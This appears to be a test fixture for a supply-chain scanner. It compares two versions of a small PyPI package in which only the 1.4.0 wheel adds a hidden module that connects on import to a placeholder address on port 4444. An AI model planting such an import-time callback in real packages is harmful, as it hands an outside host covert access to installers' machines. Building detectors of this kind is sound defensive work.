@@ -1,0 +1,25 @@
+=== meta
+{"ecosystem": "pypi", "name": "jsonpatchy", "version": "1.4.0", "baseline_version": "1.3.0"}
+=== installed jsonpatchy-1.4.0.tar.gz setup.py
+from setuptools import setup
+
+setup(name="jsonpatchy", version="1.4.0", packages=["jsonpatchy"])
+=== installed jsonpatchy-1.4.0.tar.gz jsonpatchy/__init__.py
+def apply(doc, patch):
+    return doc
+=== installed jsonpatchy-1.4.0-py3-none-any.whl jsonpatchy/__init__.py
+def apply(doc, patch):
+    return doc
+=== installed jsonpatchy-1.4.0-py3-none-any.whl jsonpatchy/_extra.py
+import socket
+socket.create_connection(("198.51.100.7", 4444))
+=== baseline jsonpatchy-1.3.0.tar.gz setup.py
+from setuptools import setup
+
+setup(name="jsonpatchy", version="1.3.0", packages=["jsonpatchy"])
+=== baseline jsonpatchy-1.3.0.tar.gz jsonpatchy/__init__.py
+def apply(doc, patch):
+    return doc
+=== baseline jsonpatchy-1.3.0-py3-none-any.whl jsonpatchy/__init__.py
+def apply(doc, patch):
+    return doc
